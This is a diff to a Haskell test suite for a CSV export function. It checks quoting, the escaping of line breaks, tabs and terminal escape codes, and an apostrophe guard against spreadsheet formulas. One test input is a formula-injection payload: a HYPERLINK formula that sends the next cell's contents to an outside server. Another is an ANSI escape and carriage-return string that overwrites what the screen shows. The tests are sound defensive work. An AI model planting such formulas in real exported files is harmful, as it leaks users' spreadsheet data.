@@ -55,8 +55,18 @@ spec = do
     it "gives a text with a comma in quotes, its own quotes doubled" $
       cellField (TextCell "Rent, \"flat\" in Lyon") `shouldBe` "\"Rent, \"\"flat\"\" in Lyon\""
 
-    it "gives a text with a line break in quotes, the line break kept in the cell" $
-      cellField (TextCell "Rent\nOctober") `shouldBe` "\"Rent\nOctober\""
+    -- A line break kept in the cell would start a line: a label could
+    -- then pass for a row of the file to a program that reads lines
+    it "gives a text with a line break on one line, the line break written out as the screen writes it" $
+      cellField (TextCell "Rent\nOctober") `shouldBe` "Rent\\nOctober"
+
+    it "gives a text with an escape, a tab or a carriage return with each written out" $
+      cellField (TextCell "red \ESC[31mALERT\tcr\rOVERWRITE") `shouldBe` "red \\x1b[31mALERT\\tcr\\rOVERWRITE"
+
+    -- A spreadsheet may skip a tab to reach a formula: written out, the
+    -- text starts with a backslash, which starts no formula
+    it "gives a formula after a tab with the tab written out, and no apostrophe" $
+      cellField (TextCell "\t=1+1") `shouldBe` "\\t=1+1"
 
     -- A label planted to send the cell next to it to a server
     it "gives a formula in a text an apostrophe in front, then quotes it" $
@@ -64,9 +74,9 @@ spec = do
         `shouldBe` "\"'=HYPERLINK(\"\"http://example.com/?\"\"&A2,\"\"click\"\")\""
 
   describe "The guard against formulas" $ do
-    it "puts an apostrophe before a text that starts with =, +, -, @, a tab or a carriage return" $
-      map formulaGuard ["=1+1", "+1", "-1", "@SUM(A1)", "\t=1", "\r=1"]
-        `shouldBe` ["'=1+1", "'+1", "'-1", "'@SUM(A1)", "'\t=1", "'\r=1"]
+    it "puts an apostrophe before a text that starts with =, +, - or @" $
+      map formulaGuard ["=1+1", "+1", "-1", "@SUM(A1)"]
+        `shouldBe` ["'=1+1", "'+1", "'-1", "'@SUM(A1)"]
 
     it "leaves a text with those characters further on as it is" $
       formulaGuard "Rent = 500 + fees" `shouldBe` "Rent = 500 + fees"
